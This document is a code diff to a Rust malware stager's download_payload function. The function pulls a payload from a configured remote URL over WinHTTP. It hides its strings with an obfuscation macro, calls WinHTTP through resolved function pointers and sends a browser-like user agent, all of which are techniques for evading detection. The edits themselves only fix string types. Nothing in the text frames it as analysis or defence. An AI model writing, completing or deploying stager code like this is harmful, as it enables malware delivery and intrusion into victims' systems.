@@ -123,9 +123,9 @@ fn to_wide(s: &str) -> Vec<u16> {
 fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
     let url = &config.url;
     
-    let https_scheme = obf_macro::obf!("https://");
-    let http_scheme = obf_macro::obf!("http://");
-    let is_https = url.starts_with(&obf_macro::obf!("https"));
+    let https_scheme = obf_macro::obf!("https://").to_string();
+    let http_scheme = obf_macro::obf!("http://").to_string();
+    let is_https = url.starts_with(obf_macro::obf!("https").as_str());
     
     let without_scheme = if url.starts_with(&https_scheme) {
         &url[https_scheme.len()..]
@@ -155,7 +155,7 @@ fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error
         ua = config.user_agent.clone();
     }
     if ua.is_empty() {
-        ua = obf_macro::obf!("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36");
+        ua = obf_macro::obf!("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36").to_string();
     }
     let ua_w = to_wide(&ua);
 
@@ -211,7 +211,7 @@ fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error
             );
 
             if h_session.is_null() {
-                Err(obf_macro::obf!("WinHttpOpen failed"))
+                Err(obf_macro::obf!("WinHttpOpen failed").to_string())
             } else {
                 let h_connect = p_win_http_connect(
                     h_session,
@@ -222,7 +222,7 @@ fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error
 
                 if h_connect.is_null() {
                     let _ = p_win_http_close_handle(h_session);
-                    Err(obf_macro::obf!("WinHttpConnect failed"))
+                    Err(obf_macro::obf!("WinHttpConnect failed").to_string())
                 } else {
                     let get_w = to_wide(&obf_macro::obf!("GET"));
                     let flags = if is_https { WINHTTP_FLAG_SECURE } else { 0 };
@@ -240,7 +240,7 @@ fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error
                     if h_request.is_null() {
                         let _ = p_win_http_close_handle(h_connect);
                         let _ = p_win_http_close_handle(h_session);
-                        Err(obf_macro::obf!("WinHttpOpenRequest failed"))
+                        Err(obf_macro::obf!("WinHttpOpenRequest failed").to_string())
                     } else {
                         let headers_ptr = if let Some(ref h) = headers_w { h.as_ptr() } else { std::ptr::null() };
                         let headers_len = if let Some(ref h) = headers_w { h.len() as u32 - 1 } else { 0 };
@@ -277,24 +277,24 @@ fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error
 
                                 if success {
                                     if payload.is_empty() {
-                                        Err(obf_macro::obf!("Payload is empty"))
+                                        Err(obf_macro::obf!("Payload is empty").to_string())
                                     } else {
                                         Ok(payload)
                                     }
                                 } else {
-                                    Err(obf_macro::obf!("WinHttpReadData failed"))
+                                    Err(obf_macro::obf!("WinHttpReadData failed").to_string())
                                 }
                             } else {
                                 let _ = p_win_http_close_handle(h_request);
                                 let _ = p_win_http_close_handle(h_connect);
                                 let _ = p_win_http_close_handle(h_session);
-                                Err(obf_macro::obf!("WinHttpReceiveResponse failed"))
+                                Err(obf_macro::obf!("WinHttpReceiveResponse failed").to_string())
                             }
                         } else {
                             let _ = p_win_http_close_handle(h_request);
                             let _ = p_win_http_close_handle(h_connect);
                             let _ = p_win_http_close_handle(h_session);
-                            Err(obf_macro::obf!("WinHttpSendRequest failed"))
+                            Err(obf_macro::obf!("WinHttpSendRequest failed").to_string())
                         }
                     }
                 }
